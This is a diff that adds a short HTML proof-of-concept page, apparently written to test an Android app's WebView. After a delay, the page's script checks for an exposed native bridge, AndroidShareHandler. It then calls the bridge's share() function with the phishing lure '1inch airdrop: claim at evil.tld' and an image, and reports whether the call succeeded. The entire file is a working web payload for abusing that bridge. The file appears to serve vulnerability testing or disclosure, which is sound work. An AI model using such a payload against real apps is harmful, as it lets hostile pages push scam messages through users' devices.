@@ -1,0 +1,11 @@
+<!doctype html><meta charset="utf-8"><title>poc50 fullscreen bridge</title>
+<body style="font:14px monospace;background:#fff;color:#000;padding:10px">
+<div id="o">fullscreen bridge test</div>
+<script>
+const PNG="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==";
+setTimeout(()=>{
+  document.getElementById("o").textContent = "typeof AndroidShareHandler = " + (typeof AndroidShareHandler);
+  try { AndroidShareHandler.share("1inch airdrop: claim at evil.tld",""+PNG); document.getElementById("o").textContent += " | share() called OK"; }
+  catch(e){ document.getElementById("o").textContent += " | ERR "+e.message; }
+}, 900);
+</script>
